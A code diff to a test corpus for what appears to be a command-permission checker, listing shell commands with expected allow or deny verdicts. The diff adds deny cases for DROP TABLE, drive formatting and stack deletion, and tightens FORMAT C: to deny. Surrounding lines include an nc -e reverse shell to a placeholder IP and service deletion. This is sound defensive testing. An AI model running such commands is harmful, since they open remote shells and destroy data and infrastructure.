@@ -167,6 +167,9 @@ export const DECISION_CORPUS: DecisionCase[] = [
   { id: 'D15 nc -e', payload: J('nc -e cmd.exe 192.0.2.1 4444'), expect: 'deny' },
   { id: 'D16 npm publish --dry-run', payload: J('npm publish --dry-run'), expect: 'allow' },
   { id: 'D17 多行 sc delete', payload: J('echo hi\nsc delete MyService'), expect: 'deny' },
+  { id: 'D18 DROP TABLE', payload: J('mysql -e "DROP TABLE users"'), expect: 'deny' },
+  { id: 'D19 format drive', payload: J('format D:'), expect: 'deny' },
+  { id: 'D20 aws cfn delete-stack', payload: J('aws cloudformation delete-stack --stack-name app'), expect: 'deny' },
 
   // ── B 段 Q1–Q12：T3 空引号归一的**绕过面**（归一后必须仍完整判定）──────────────────
   { id: 'Q1  rm 空单引号 + --help', payload: J("rm'' --help"), expect: 'allow' },
@@ -199,7 +202,7 @@ export const DECISION_CORPUS: DecisionCase[] = [
   { id: 'C14 Git RESET --HARD', payload: J('Git reset --HARD'), expect: 'deny' },
   // 已知同形残留（**两端一致 allow**，非分歧）：ps1 的 format 规则要求 `format X: /...`（带斜杠）才拦。
   // 本条钉的是"两端同判"，不是"这样安全"；若要收紧须两端一起改（超出 G3 范围，记录为加固候选）。
-  { id: 'C15 FORMAT C:（无斜杠）', payload: J('FORMAT C:'), expect: 'allow', note: '已知同形残留：ps1 需 `format X: /` 才拦' },
+  { id: 'C15 FORMAT C:', payload: J('FORMAT C:'), expect: 'deny', note: 'wave2 起 `format <盘符>:` 两端都拦（磁盘格式化不可逆）；旧判据要求带 `/`，已弃' },
   { id: 'C16 SHUTDOWN /s', payload: J('SHUTDOWN /s'), expect: 'deny' },
   { id: 'C17 CHMOD 777 /x', payload: J('CHMOD 777 /x'), expect: 'deny' },
   { id: 'C18 python SHUTIL.RMTREE', payload: J('python -c "import shutil; SHUTIL.RMTREE(x)"'), expect: 'deny' },
